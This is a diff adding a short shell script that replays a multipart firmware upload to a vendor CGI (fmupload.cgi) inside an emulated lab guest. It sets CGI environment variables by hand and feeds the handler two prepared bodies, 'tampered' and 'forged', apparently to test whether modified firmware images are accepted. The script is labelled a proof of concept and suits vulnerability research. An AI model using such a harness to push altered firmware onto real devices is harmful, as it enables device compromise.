@@ -1,0 +1,11 @@
+#!/bin/sh
+# In-guest replay: run the vendor CGI exactly as lighttpd's mod_cgi would (env + body on stdin).
+export PATH=/bin:/sbin:/usr/bin:/usr/sbin
+export REQUEST_METHOD=POST REQUEST_URI=/goform/formUpload QUERY_STRING=submit-url=/tlaccept.html
+export CONTENT_TYPE='multipart/form-data; boundary=----PoCboundary' REDIRECT_STATUS=200 GATEWAY_INTERFACE=CGI/1.1 SERVER_PROTOCOL=HTTP/1.1 REMOTE_ADDR=192.168.0.2
+echo REPLAY_BEGIN_tampered; ls -l /lab/tampered.bin.body
+HTTP_CONTENT_LENGTH=5398683 /web/cgi-bin/fmupload.cgi < /lab/tampered.bin.body; echo "[cgi parent exit=$?]"
+echo REPLAY_END_tampered
+echo REPLAY_BEGIN_forged; ls -l /lab/forged.bin.body
+HTTP_CONTENT_LENGTH=5398683 /web/cgi-bin/fmupload.cgi < /lab/forged.bin.body; echo "[cgi parent exit=$?]"
+echo REPLAY_END_forged
